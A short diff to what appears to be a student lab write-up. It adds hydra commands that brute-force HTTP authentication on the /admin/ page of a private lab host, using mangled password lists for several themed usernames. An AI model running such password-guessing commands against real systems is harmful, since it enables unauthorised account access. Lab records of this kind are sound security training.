@@ -81,7 +81,10 @@ deliverbale 5:
 * used hydra
 ```
 hydra -l bilbo -P bilbo.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
-# command will take a bit of time to do its thing
+hydra -l frodo -P frodo.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
+hydra -l pippin -P pippin.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
+hydra -l samwise -P samwise.mangled.txt -s 80 -f 10.0.5.21 http-get /admin/
+# commands will take a bit of time to do its thing
 ```
 
 
